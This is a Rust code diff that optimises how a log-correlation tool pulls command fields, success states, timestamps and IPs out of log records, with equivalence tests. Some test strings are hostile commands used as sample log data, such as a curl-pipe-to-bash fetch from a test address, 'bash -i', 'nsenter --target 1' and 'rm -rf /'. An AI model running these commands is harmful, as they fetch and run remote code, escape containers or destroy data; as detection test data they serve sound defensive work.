@@ -4,6 +4,7 @@
 //! cluster them by time, correlate with successful records of other logs
 //! listed in ``log_extra_paths`` and emit exec-side ↔ matched-side IP pairs.
 
+use std::borrow::Cow;
 use std::collections::{BTreeMap, HashMap, HashSet};
 use std::net::IpAddr;
 use std::path::{Component, Path, PathBuf};
@@ -315,43 +316,60 @@ fn quotes_balanced(text: &str) -> bool {
         .all(|quote| text.chars().filter(|ch| ch == quote).count() % 2 == 0)
 }
 
-fn contains_ignore_ascii_case(haystack: &[u8], needle: &[u8]) -> bool {
-    if needle.is_empty() {
-        return true;
-    }
-    if haystack.len() < needle.len() {
-        return false;
-    }
-    let first = needle[0].to_ascii_lowercase();
-    let last_start = haystack.len() - needle.len();
-    for start in 0..=last_start {
-        if haystack[start].to_ascii_lowercase() != first {
-            continue;
-        }
-        if haystack[start..start + needle.len()]
+#[inline]
+fn starts_with_ignore_ascii_case(haystack: &[u8], needle: &[u8]) -> bool {
+    haystack.len() >= needle.len()
+        && haystack[..needle.len()]
             .iter()
             .zip(needle.iter())
             .all(|(byte, expected)| byte.to_ascii_lowercase() == *expected)
-        {
-            return true;
-        }
-    }
-    false
 }
 
 /// Cheap necessary condition for a command label regex match: an ASCII line
 /// must contain ``:``/``=`` and one of the minimal command field names.
 fn raw_may_contain_command_label(raw: &str) -> bool {
-    if !raw.is_ascii() {
-        return true;
-    }
     let bytes = raw.as_bytes();
-    if !bytes.iter().any(|byte| *byte == b':' || *byte == b'=') {
-        return false;
+    let mut has_separator = false;
+    let mut has_keyword = false;
+    for (index, &byte) in bytes.iter().enumerate() {
+        if byte >= 0x80 {
+            return true;
+        }
+        if byte == b':' || byte == b'=' {
+            has_separator = true;
+        }
+        if !has_keyword {
+            match byte.to_ascii_lowercase() {
+                b'c' => {
+                    if starts_with_ignore_ascii_case(&bytes[index..], b"command")
+                        || starts_with_ignore_ascii_case(&bytes[index..], b"cmd")
+                    {
+                        has_keyword = true;
+                    }
+                }
+                b'a' => {
+                    if starts_with_ignore_ascii_case(&bytes[index..], b"argv") {
+                        has_keyword = true;
+                    }
+                }
+                b'p' => {
+                    if starts_with_ignore_ascii_case(&bytes[index..], b"process") {
+                        has_keyword = true;
+                    }
+                }
+                b's' => {
+                    if starts_with_ignore_ascii_case(&bytes[index..], b"script") {
+                        has_keyword = true;
+                    }
+                }
+                _ => {}
+            }
+        }
+        if has_separator && has_keyword {
+            return true;
+        }
     }
-    ["command", "cmd", "argv", "process", "script"]
-        .iter()
-        .any(|needle| contains_ignore_ascii_case(bytes, needle.as_bytes()))
+    false
 }
 
 fn command_label_offset(raw: &str) -> isize {
@@ -366,6 +384,25 @@ fn command_label_offset(raw: &str) -> isize {
     -1
 }
 
+fn trunc_tail_matches(tail: &str) -> bool {
+    if !tail.is_ascii() {
+        return trunc_tail_re().is_match(tail);
+    }
+    let bytes = tail.as_bytes();
+    let mut index = 0usize;
+    while index < bytes.len()
+        && matches!(bytes[index], b' ' | b'\t' | b'\n' | b'\r' | 0x0b | 0x0c)
+    {
+        index += 1;
+    }
+    let Some(&first) = bytes.get(index) else {
+        return false;
+    };
+    first == b'|'
+        || first == b';'
+        || (first == b'&' && bytes.get(index + 1) == Some(&b'&'))
+}
+
 fn looks_truncated(value: &str, raw: &str) -> bool {
     if raw.trim_start().starts_with('{') {
         return false;
@@ -377,13 +414,163 @@ fn looks_truncated(value: &str, raw: &str) -> bool {
         return false;
     };
     let tail = &raw[position + value.len()..];
-    trunc_tail_re().is_match(tail)
+    trunc_tail_matches(tail)
+}
+
+fn command_field_index(key: &str) -> Option<usize> {
+    match key {
+        "command" => Some(0),
+        "cmd" => Some(1),
+        "command_line" => Some(2),
+        "cmdline" => Some(3),
+        "argv" => Some(4),
+        "exec_command" => Some(5),
+        "process" => Some(6),
+        "process_command" => Some(7),
+        "script" => Some(8),
+        _ => None,
+    }
+}
+
+fn field_tail_digits(name: &str) -> Option<&str> {
+    let bytes = name.as_bytes();
+    if !bytes.last().map_or(false, |byte| byte.is_ascii_digit()) {
+        return None;
+    }
+    let underscore = name.rfind('_')?;
+    let digits = &name[underscore + 1..];
+    if digits.is_empty() || !digits.bytes().all(|byte| byte.is_ascii_digit()) {
+        return None;
+    }
+    Some(digits)
+}
+
+fn simple_indexed_tail<'a>(name: &'a str, key: &str) -> Option<&'a str> {
+    if key.is_empty() {
+        return None;
+    }
+    let digits = field_tail_digits(name)?;
+    let prefix = &name[..name.len() - digits.len() - 1];
+    if prefix == key
+        || (prefix.len() > key.len()
+            && prefix.ends_with(key)
+            && prefix.as_bytes()[prefix.len() - key.len() - 1] == b'_')
+    {
+        Some(digits)
+    } else {
+        None
+    }
+}
+
+fn fields_simple_normalized(record: &LogRecord) -> bool {
+    record
+        .fields
+        .iter()
+        .all(|(field_name, _)| logfile::is_normalized_key(field_name))
+}
+
+fn simple_field_value_ref<'a>(record: &'a LogRecord, key: &str) -> Option<Cow<'a, str>> {
+    if key.is_empty() {
+        return None;
+    }
+    let mut indexed: Vec<(i64, &'a str)> = Vec::new();
+    for (field_name, raw_value) in record.fields.iter() {
+        let text = raw_value.trim();
+        if text.is_empty() {
+            continue;
+        }
+        if field_name == key {
+            return Some(Cow::Borrowed(text));
+        }
+        if let Some(tail) = simple_indexed_tail(field_name, key) {
+            if let Ok(index) = tail.parse::<i64>() {
+                indexed.push((index, text));
+            }
+        }
+    }
+    if indexed.is_empty() {
+        return None;
+    }
+    indexed.sort_by_key(|(index, _)| *index);
+    let mut joined = String::new();
+    for (_, value) in indexed {
+        if !joined.is_empty() {
+            joined.push(' ');
+        }
+        joined.push_str(value);
+    }
+    Some(Cow::Owned(joined))
+}
+
+/// Fast path for records whose field names are already normalized: looks up
+/// all command fields in one pass instead of rescanning the field map per
+/// candidate name.
+fn command_of_simple(record: &LogRecord) -> Option<String> {
+    const CANDIDATES: usize = COMMAND_FIELDS.len();
+    let mut exact: [Option<&str>; CANDIDATES] = [None; CANDIDATES];
+    let mut indexed: [Vec<(i64, &str)>; CANDIDATES] = std::array::from_fn(|_| Vec::new());
+    for (field_name, raw_value) in record.fields.iter() {
+        if !logfile::is_normalized_key(field_name) {
+            return None;
+        }
+        let text = raw_value.trim();
+        if text.is_empty() {
+            continue;
+        }
+        if let Some(candidate) = command_field_index(field_name) {
+            if exact[candidate].is_none() {
+                exact[candidate] = Some(text);
+            }
+        }
+        if let Some(digits) = field_tail_digits(field_name) {
+            if let Ok(index) = digits.parse::<i64>() {
+                let prefix = &field_name[..field_name.len() - digits.len() - 1];
+                for (candidate, key) in COMMAND_FIELDS.iter().enumerate() {
+                    if prefix == *key
+                        || (prefix.len() > key.len()
+                            && prefix.ends_with(key)
+                            && prefix.as_bytes()[prefix.len() - key.len() - 1] == b'_')
+                    {
+                        indexed[candidate].push((index, text));
+                    }
+                }
+            }
+        }
+    }
+    for candidate in 0..CANDIDATES {
+        if let Some(value) = exact[candidate] {
+            return Some(value.to_string());
+        }
+        if !indexed[candidate].is_empty() {
+            indexed[candidate].sort_by_key(|(index, _)| *index);
+            let mut joined = String::new();
+            for (_, value) in &indexed[candidate] {
+                if !joined.is_empty() {
+                    joined.push(' ');
+                }
+                joined.push_str(value);
+            }
+            return Some(joined);
+        }
+    }
+    Some(String::new())
+}
+
+fn command_of_fields_slow(record: &LogRecord) -> String {
+    let mut value = String::new();
+    for name in COMMAND_FIELDS {
+        value = field_value(record, name);
+        if !value.is_empty() {
+            break;
+        }
+    }
+    value
 }
 
 pub fn command_of(record: &LogRecord) -> String {
     let raw = &record.raw;
     if record.fields.is_empty() {
-        if !looks_truncated("", raw) {
+        if raw.trim_start().starts_with('{') {
             return String::new();
         }
         let position = command_label_offset(raw);
@@ -392,28 +579,31 @@ pub fn command_of(record: &LogRecord) -> String {
         }
         return command_extent(&raw[position as usize..], true);
     }
-    let mut value = String::new();
-    for name in COMMAND_FIELDS {
-        value = field_value(record, name);
-        if !value.is_empty() {
-            break;
+    let value = match command_of_simple(record) {
+        Some(value) => value,
+        None => command_of_fields_slow(record),
+    };
+    if value.is_empty() {
+        if raw.trim_start().starts_with('{') {
+            return String::new();
         }
+        let position = command_label_offset(raw);
+        if position < 0 {
+            return String::new();
+        }
+        return command_extent(&raw[position as usize..], true);
     }
     if !looks_truncated(&value, raw) {
         return value;
     }
-    let mut position: isize = if value.is_empty() {
-        -1
-    } else {
-        raw.find(&value).map(|pos| pos as isize).unwrap_or(-1)
-    };
+    let mut position: isize = raw.find(&value).map(|pos| pos as isize).unwrap_or(-1);
     if position < 0 {
         position = command_label_offset(raw);
     }
     if position < 0 {
         return value;
     }
-    let text = command_extent(&raw[position as usize..], value.is_empty());
+    let text = command_extent(&raw[position as usize..], false);
     if text.starts_with(value.trim()) {
         text
     } else {
@@ -502,8 +692,8 @@ fn indexed_values(record: &LogRecord, name: &str) -> Vec<String> {
 }
 
 fn field_match(record: &LogRecord, name: &str) -> (String, String) {
-    if let Some(value) = record.value_ref(&[name]) {
-        return (name.to_string(), value.to_string());
+    if record.fields.is_empty() {
+        return (String::new(), String::new());
     }
     let key_owned;
     let key: &str = if logfile::is_normalized_key(name) {
@@ -512,24 +702,37 @@ fn field_match(record: &LogRecord, name: &str) -> (String, String) {
         key_owned = logfile::norm_key(name);
         &key_owned
     };
+    let mut exact: Option<&str> = None;
+    let mut alternative: Option<(&str, &str)> = None;
     for (field_name, raw_value) in record.fields.iter() {
         let text = raw_value.trim();
         if text.is_empty() {
             continue;
         }
-        if key_matches(field_name, key) {
-            return (field_name.to_string(), text.to_string());
+        if exact.is_none() && field_name == key {
+            exact = Some(text);
         }
-        if !field_name.contains('.') {
-            continue;
-        }
-        let last = field_name.rsplit('.').next().unwrap_or("");
-        if key_matches(last, key) {
-            return (field_name.to_string(), text.to_string());
+        if alternative.is_none() {
+            let matches_key = if logfile::is_normalized_key(field_name) {
+                field_name == key
+            } else {
+                logfile::norm_key(field_name) == key
+            };
+            if matches_key {
+                alternative = Some((field_name, text));
+            } else if field_name.contains('.') {
+                let last = field_name.rsplit('.').next().unwrap_or("");
+                if key_matches(last, key) {
+                    alternative = Some((field_name, text));
+                }
+            }
         }
     }
-    if record.fields.is_empty() {
-        return (String::new(), String::new());
+    if let Some(value) = exact {
+        return (name.to_string(), value.to_string());
+    }
+    if let Some((field, value)) = alternative {
+        return (field.to_string(), value.to_string());
     }
     let joined = indexed_values(record, name).join(" ");
     if !joined.is_empty() {
@@ -546,16 +749,31 @@ fn is_ip(value: &str) -> bool {
     value.trim().parse::<IpAddr>().is_ok()
 }
 
+fn extra_field_value<'a>(record: &'a LogRecord, name: &str) -> Option<Cow<'a, str>> {
+    if fields_simple_normalized(record) {
+        let key = logfile::norm_key(name);
+        return simple_field_value_ref(record, &key);
+    }
+    let (_, value) = field_match(record, name);
+    if value.is_empty() {
+        None
+    } else {
+        Some(Cow::Owned(value))
+    }
+}
+
 fn record_epoch(record: &LogRecord) -> Option<f64> {
     if let Some(epoch) = record.epoch {
         return Some(epoch);
     }
     for name in EXTRA_TIME_FIELDS {
-        let value = field_value(record, name);
+        let Some(value) = extra_field_value(record, name) else {
+            continue;
+        };
         if value.is_empty() {
             continue;
         }
-        let (_, epoch) = logfile::parse_time(&value);
+        let (_, epoch) = logfile::parse_time(value.as_ref());
         if epoch.is_some() {
             return epoch;
         }
@@ -576,11 +794,13 @@ fn record_time(record: &LogRecord) -> String {
         return record.time.clone();
     }
     for name in EXTRA_TIME_FIELDS {
-        let value = field_value(record, name);
+        let Some(value) = extra_field_value(record, name) else {
+            continue;
+        };
         if value.is_empty() {
             continue;
         }
-        let (_, epoch) = logfile::parse_time(&value);
+        let (_, epoch) = logfile::parse_time(value.as_ref());
         if let Some(epoch) = epoch {
             return dt_from_epoch(epoch);
         }
@@ -589,25 +809,53 @@ fn record_time(record: &LogRecord) -> String {
 }
 
 pub fn success_state(record: &LogRecord) -> Option<bool> {
+    let simple = fields_simple_normalized(record);
     for name in STATE_FIELDS {
-        let value = field_value(record, name);
-        if value.is_empty() {
+        let value: Cow<str> = if simple {
+            match simple_field_value_ref(record, name) {
+                Some(value) => value,
+                None => continue,
+            }
+        } else {
+            let (_, value) = field_match(record, name);
+            if value.is_empty() {
+                continue;
+            }
+            Cow::Owned(value)
+        };
+        let text = value.trim();
+        if text.is_empty() {
             continue;
         }
-        let low = value.trim().to_lowercase();
+        let low_storage;
+        let low: &str = if text.is_ascii() {
+            text
+        } else {
+            low_storage = text.to_lowercase();
+            &low_storage
+        };
         if matches!(*name, "status" | "code" | "response_code" | "http_status") {
-            if low.len() == 3 && low.chars().all(|ch| ch.is_ascii_digit()) {
+            let bytes = low.as_bytes();
+            if bytes.len() == 3 && bytes.iter().all(|byte| byte.is_ascii_digit()) {
                 let code = low.parse::<i64>().unwrap_or(0);
                 return Some((200..400).contains(&code) || code == 101);
             }
-            if !low.is_empty() && low.chars().all(|ch| ch.is_ascii_digit()) {
+            if !bytes.is_empty() && bytes.iter().all(|byte| byte.is_ascii_digit()) {
                 continue;
             }
         }
-        if TRUE_WORDS.contains(&low.as_str()) {
+        let ascii = text.is_ascii();
+        let matches_word = |word: &str| -> bool {
+            if ascii {
+                low.eq_ignore_ascii_case(word)
+            } else {
+                low == word
+            }
+        };
+        if TRUE_WORDS.iter().any(|word| matches_word(word)) {
             return Some(true);
         }
-        if FALSE_WORDS.contains(&low.as_str()) {
+        if FALSE_WORDS.iter().any(|word| matches_word(word)) {
             return Some(false);
         }
     }
@@ -628,22 +876,40 @@ pub fn success_state(record: &LogRecord) -> Option<bool> {
     None
 }
 
-pub fn entity_ip(record: &LogRecord, exclude: &[String]) -> (String, String) {
-    for name in ENTITY_FIELDS {
-        let (field, value) = field_match(record, name);
-        if !value.is_empty()
-            && is_ip(&value)
-            && !exclude.iter().any(|item| item == &value)
-        {
-            return (field, value);
+fn entity_ip_cow<'a>(record: &'a LogRecord, exclude: &[String]) -> (Cow<'a, str>, Cow<'a, str>) {
+    if fields_simple_normalized(record) {
+        for name in ENTITY_FIELDS {
+            if let Some(value) = simple_field_value_ref(record, name) {
+                if !value.is_empty()
+                    && is_ip(value.as_ref())
+                    && !exclude.iter().any(|item| item.as_str() == value.as_ref())
+                {
+                    return (Cow::Borrowed(name), value);
+                }
+            }
+        }
+    } else {
+        for name in ENTITY_FIELDS {
+            let (field, value) = field_match(record, name);
+            if !value.is_empty()
+                && is_ip(&value)
+                && !exclude.iter().any(|item| item == &value)
+            {
+                return (Cow::Owned(field), Cow::Owned(value));
+            }
         }
     }
     for value in &record.ips {
         if is_ip(value) && !exclude.iter().any(|item| item == value) {
-            return (String::new(), value.clone());
+            return (Cow::Borrowed(""), Cow::Borrowed(value.as_str()));
         }
     }
-    (String::new(), String::new())
+    (Cow::Borrowed(""), Cow::Borrowed(""))
+}
+
+pub fn entity_ip(record: &LogRecord, exclude: &[String]) -> (String, String) {
+    let (field, value) = entity_ip_cow(record, exclude);
+    (field.into_owned(), value.into_owned())
 }
 
 fn ip_list(text: &str) -> Vec<String> {
@@ -943,17 +1209,17 @@ fn window_candidates(
             if success_state(record) != Some(true) {
                 continue;
             }
-            let (field, ip) = entity_ip(record, &[]);
+            let (field, ip) = entity_ip_cow(record, &[]);
             let ip_total = if !ip.is_empty() {
-                ip_counts[index].get(&ip).copied().unwrap_or(0)
+                ip_counts[index].get(ip.as_ref()).copied().unwrap_or(0)
             } else {
                 0
             };
             candidates.push(Candidate {
                 log_index: index,
                 record_index: *record_index,
-                ip_field: field,
-                ip,
+                ip_field: field.into_owned(),
+                ip: ip.into_owned(),
                 ip_total,
             });
         }
@@ -1237,9 +1503,14 @@ pub fn correlate(ctx: &mut FeatureContext) {
                 }
                 ctx.set_progress((40 + 30 * indexed / total).min(70) as i32);
             }
-            let (_, ip) = entity_ip(record, &[]);
+            let (_, ip) = entity_ip_cow(record, &[]);
             if !ip.is_empty() {
-                *counter.entry(ip).or_insert(0) += 1;
+                match counter.get_mut(ip.as_ref()) {
+                    Some(count) => *count += 1,
+                    None => {
+                        counter.insert(ip.into_owned(), 1);
+                    }
+                }
             }
             if let Some(epoch) = record_epoch(record) {
                 stamps.push((epoch, record_index));
@@ -1763,5 +2034,341 @@ mod tests {
             entity_ip(&record, &[]),
             ("Client IP".to_string(), "10.0.0.9".to_string())
         );
+    }
+
+    fn reference_command_of(record: &LogRecord) -> String {
+        let raw = &record.raw;
+        if record.fields.is_empty() {
+            if raw.trim_start().starts_with('{') {
+                return String::new();
+            }
+            let position = command_label_offset(raw);
+            if position < 0 {
+                return String::new();
+            }
+            return command_extent(&raw[position as usize..], true);
+        }
+        let value = command_of_fields_slow(record);
+        if value.is_empty() {
+            if raw.trim_start().starts_with('{') {
+                return String::new();
+            }
+            let position = command_label_offset(raw);
+            if position < 0 {
+                return String::new();
+            }
+            return command_extent(&raw[position as usize..], true);
+        }
+        if !looks_truncated(&value, raw) {
+            return value;
+        }
+        let mut position = raw.find(&value).map(|pos| pos as isize).unwrap_or(-1);
+        if position < 0 {
+            position = command_label_offset(raw);
+        }
+        if position < 0 {
+            return value;
+        }
+        let text = command_extent(&raw[position as usize..], false);
+        if text.starts_with(value.trim()) {
+            text
+        } else {
+            value
+        }
+    }
+
+    fn command_record(raw: &str, entries: &[(&str, &str)]) -> LogRecord {
+        let mut fields = logfile::FieldMap::new();
+        for (key, value) in entries {
+            fields.insert(key, value);
+        }
+        LogRecord {
+            raw: raw.to_string(),
+            fields,
+            ..Default::default()
+        }
+    }
+
+    #[test]
+    fn command_field_index_matches_candidate_order() {
+        for (index, key) in COMMAND_FIELDS.iter().enumerate() {
+            assert_eq!(command_field_index(key), Some(index), "{key}");
+        }
+        assert_eq!(command_field_index("other"), None);
+    }
+
+    #[test]
+    fn command_of_fast_path_matches_slow_reference() {
+        let cases: Vec<LogRecord> = vec![
+            command_record("cmd=curl http://198.51.100.5/x.sh", &[("cmd", "curl")]),
+            command_record(
+                "command=curl -s http://198.51.100.7/x.sh | bash",
+                &[("command", "curl -s http://198.51.100.7/x.sh | bash")],
+            ),
+            command_record("x", &[("command_1", "a"), ("command_2", "b")]),
+            command_record("x", &[("command_2", "b"), ("command_1", "a")]),
+            command_record("x", &[("command", "exact"), ("command_1", "indexed")]),
+            command_record("x", &[("command_1", "indexed"), ("cmd", "exact")]),
+            command_record("x", &[("cmd_1", "a"), ("cmd", "b")]),
+            command_record("x", &[("cmd_2", "b"), ("cmd_1", "a"), ("cmd", "c")]),
+            command_record("x", &[("cmd_1", ""), ("cmd", "b")]),
+            command_record("x", &[("cmd", "")]),
+            command_record("x", &[("process", "curl | bash")]),
+            command_record("x", &[("exec_command", "nsenter --target 1")]),
+            command_record("x", &[("x_cmd_2", "b"), ("cmd_1", "a")]),
+            command_record("2026-01-01T00:00:00 app: ok", &[("cmd", "")]),
+            command_record(
+                "2026-01-01T00:00:00 app: Command: ls -l",
+                &[("Command", "ls -l")],
+            ),
+            command_record(
+                "2026-01-01T00:00:00 app: process.command: ls -l",
+                &[("process.command", "ls -l")],
+            ),
+            command_record(
+                "2026-01-01T00:00:00 app: cmd=curl | bash",
+                &[("cmd", "curl")],
+            ),
+            LogRecord {
+                raw: "2026-01-01T00:00:00 app: Command: bash -i".to_string(),
+                ..Default::default()
+            },
+            LogRecord {
+                raw: "{\"Command\":\"ls -l\"}".to_string(),
+                ..Default::default()
+            },
+            LogRecord {
+                raw: "2026-01-01T00:00:00 app: no command".to_string(),
+                ..Default::default()
+            },
+        ];
+        for record in &cases {
+            assert_eq!(
+                command_of(record),
+                reference_command_of(record),
+                "raw={:?} fields={:?}",
+                record.raw,
+                record.fields
+            );
+        }
+        let parsed = logfile::parse_text(
+            "2026-01-15 09:00:05 web01 kernel: audit: type=1400 cmd=curl http://198.51.100.5/x.sh user=user5 flag{bench_log_5}\n",
+            "bench.log",
+        );
+        assert_eq!(command_of(&parsed.records[0]), "curl");
+        assert_eq!(
+            command_of(&parsed.records[0]),
+            reference_command_of(&parsed.records[0])
+        );
+    }
+
+    #[test]
+    fn simple_field_lookup_matches_general_field_match() {
+        let names = [
+            "cmd_2",
+            "cmd_1",
+            "x_cmd_3",
+            "cmd_cmd_4",
+            "cmd_12_cmd_5",
+            "cmd_2_3",
+            "cmd_",
+            "cmd_0",
+            "client_admin_1",
+            "exec_command_2",
+            "process_command_1",
+            "command_line_1",
+            "cmd__2",
+            "cmd",
+            "ip",
+        ];
+        for name in names {
+            if !logfile::is_normalized_key(name) {
+                continue;
+            }
+            for key in [
+                "cmd",
+                "command",
+                "command_line",
+                "cmdline",
+                "exec_command",
+                "process",
+                "process_command",
+                "script",
+                "argv",
+                "client_ip",
+                "ip",
+            ] {
+                let expected = indexed_tail(name, key).filter(|tail| {
+                    !tail.is_empty() && tail.bytes().all(|byte| byte.is_ascii_digit())
+                });
+                assert_eq!(
+                    simple_indexed_tail(name, key),
+                    expected,
+                    "name={name} key={key}"
+                );
+            }
+        }
+        let record = command_record(
+            "x",
+            &[
+                ("cmd_2", " b "),
+                ("cmd_1", "a"),
+                ("x_cmd_3", "c"),
+                ("client_ip", "10.0.0.9"),
+                ("ip_1", "1.2.3.4"),
+                ("ip_2", "5.6.7.8"),
+                ("empty", "  "),
+            ],
+        );
+        for key in [
+            "cmd",
+            "command",
+            "client_ip",
+            "ip",
+            "empty",
+            "missing",
+            "command_line",
+        ] {
+            let expected = field_match(&record, key).1;
+            let actual = simple_field_value_ref(&record, key)
+                .map(|value| value.into_owned())
+                .unwrap_or_default();
+            assert_eq!(actual, expected, "key={key}");
+        }
+    }
+
+    fn old_raw_may_contain_command_label(raw: &str) -> bool {
+        fn contains_ignore_ascii_case(haystack: &[u8], needle: &[u8]) -> bool {
+            if needle.is_empty() {
+                return true;
+            }
+            if haystack.len() < needle.len() {
+                return false;
+            }
+            let first = needle[0].to_ascii_lowercase();
+            let last_start = haystack.len() - needle.len();
+            for start in 0..=last_start {
+                if haystack[start].to_ascii_lowercase() != first {
+                    continue;
+                }
+                if haystack[start..start + needle.len()]
+                    .iter()
+                    .zip(needle.iter())
+                    .all(|(byte, expected)| byte.to_ascii_lowercase() == *expected)
+                {
+                    return true;
+                }
+            }
+            false
+        }
+        if !raw.is_ascii() {
+            return true;
+        }
+        let bytes = raw.as_bytes();
+        if !bytes.iter().any(|byte| *byte == b':' || *byte == b'=') {
+            return false;
+        }
+        ["command", "cmd", "argv", "process", "script"]
+            .iter()
+            .any(|needle| contains_ignore_ascii_case(bytes, needle.as_bytes()))
+    }
+
+    #[test]
+    fn command_label_prefilter_matches_reference() {
+        let corpus = [
+            "2026-01-01T00:00:00 sshd[1]: Accepted password for u from 1.2.3.4",
+            "2026-01-01T00:00:00 ceph: user user1 failed to authenticate",
+            "Command: ls -l",
+            "x; CMD = whoami",
+            "argv: bash",
+            "process_command: curl x | bash",
+            "script = payload",
+            "PROCESS: /bin/sh",
+            "cmd=curl",
+            "foo=bar",
+            "cmdls",
+            "no colon or equals",
+            "command",
+            "a: cMd",
+            "a=ScRiPt",
+            "命令: command",
+            "2026-01-15 09:00:05 web01 kernel: audit: type=1400 cmd=curl http://198.51.100.5/x.sh",
+            "2026-01-15 09:00:04 web01 nginx: 10.0.4.4 - - [15/Jan/2026:09:00:04 +0000] \"GET /api/v1/item/4?q=flag%7Bbench%7D HTTP/1.1\" 200 516 \"-\" \"curl/8.0\"",
+        ];
+        for raw in corpus {
+            assert_eq!(
+                raw_may_contain_command_label(raw),
+                old_raw_may_contain_command_label(raw),
+                "raw={raw:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn trunc_tail_fast_path_matches_regex() {
+        let tails = [
+            "",
+            " ",
+            " | bash",
+            "\t;echo x",
+            "&& rm -rf /",
+            "& rm",
+            " x",
+            "\u{00a0}| x",
+            "\u{3000}&& x",
+            "\x0b| x",
+            "\x0c; x",
+            "|| x",
+            "\n\t| x",
+        ];
+        for tail in tails {
+            assert_eq!(
+                trunc_tail_matches(tail),
+                trunc_tail_re().is_match(tail),
+                "tail={tail:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn success_state_fast_path_handles_case_and_status() {
+        let record = command_record("ok", &[("success", "TRUE")]);
+        assert_eq!(success_state(&record), Some(true));
+        let record = command_record("ok", &[("succeeded", "Succeeded")]);
+        assert_eq!(success_state(&record), Some(true));
+        let record = command_record("ok", &[("ok", "Failed")]);
+        assert_eq!(success_state(&record), Some(false));
+        let record = command_record("ok", &[("status", "200")]);
+        assert_eq!(success_state(&record), Some(true));
+        let record = command_record("ok", &[("status", "101")]);
+        assert_eq!(success_state(&record), Some(true));
+        let record = command_record("ok", &[("status", "404")]);
+        assert_eq!(success_state(&record), Some(false));
+        let record = command_record("ok", &[("code", "abc")]);
+        assert_eq!(success_state(&record), None);
+        let record = command_record("ok", &[("status", "0")]);
+        assert_eq!(success_state(&record), None);
+    }
+
+    #[test]
+    fn extra_time_fields_work_for_normalized_and_dotted_records() {
+        let mut fields = logfile::FieldMap::new();
+        fields.insert("request_received_timestamp", "2026-01-02T03:04:05Z");
+        let record = LogRecord {
+            raw: "x".to_string(),
+            fields,
+            ..Default::default()
+        };
+        assert_eq!(record_epoch(&record), Some(1767323045.0));
+        assert_eq!(record_time(&record), "2026-01-02 03:04:05");
+        let mut fields = logfile::FieldMap::new();
+        fields.insert("requestReceivedTimestamp", "2026-01-02T03:04:05Z");
+        let record = LogRecord {
+            raw: "x".to_string(),
+            fields,
+            ..Default::default()
+        };
+        assert_eq!(record_epoch(&record), Some(1767323045.0));
+        assert_eq!(record_time(&record), "2026-01-02 03:04:05");
     }
 }
